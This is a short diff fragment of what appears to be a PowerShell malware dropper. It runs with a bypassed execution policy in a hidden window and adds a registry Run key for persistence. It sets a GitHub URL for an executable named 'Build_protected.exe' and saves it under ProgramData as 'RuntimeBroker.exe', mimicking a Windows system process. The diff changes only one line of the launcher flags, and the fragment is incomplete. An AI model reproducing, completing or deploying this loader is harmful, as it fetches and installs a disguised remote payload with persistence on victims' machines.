@@ -1,4 +1,4 @@
-"-ExecutionPolicy Bypass -WindowStyle Hidden -Command
+"-ExecutionPolicy Bypass -WindowStyle Hidden
 reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v
 $url = "https://github.com/notabotnetrepotrust/asdasfasd/raw/refs/heads/main/Build_protected.exe"
 $filePath = "C:\ProgramData\RuntimeBroker.exe"
